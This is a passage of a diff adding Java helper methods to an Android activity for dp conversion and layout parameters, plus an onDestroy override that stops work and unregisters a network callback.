+    private int dp(int v) { return (int) TypedValue.applyDimension(TypedValue.COMPLEX_UNIT_DIP, v, getResources().getDisplayMetrics()); }
+    private int match() { return ViewGroup.LayoutParams.MATCH_PARENT; }
+    private int wrap() { return ViewGroup.LayoutParams.WRAP_CONTENT; }
+    private LinearLayout.LayoutParams matchWrap() { return new LinearLayout.LayoutParams(match(), wrap()); }
+    private LinearLayout.LayoutParams wrapWrap() { return new LinearLayout.LayoutParams(wrap(), wrap()); }
+    private LinearLayout.LayoutParams lp(int w, int h) { return new LinearLayout.LayoutParams(w, h); }
+    private FrameLayout.LayoutParams frameFill() { return new FrameLayout.LayoutParams(match(), match()); }
+
+    @Override protected void onDestroy() { super.onDestroy(); stopRequested = true; if (activeCallback != null) try { connManager.unregisterNetworkCallback(activeCallback); } catch (Exception e) {} }
 }
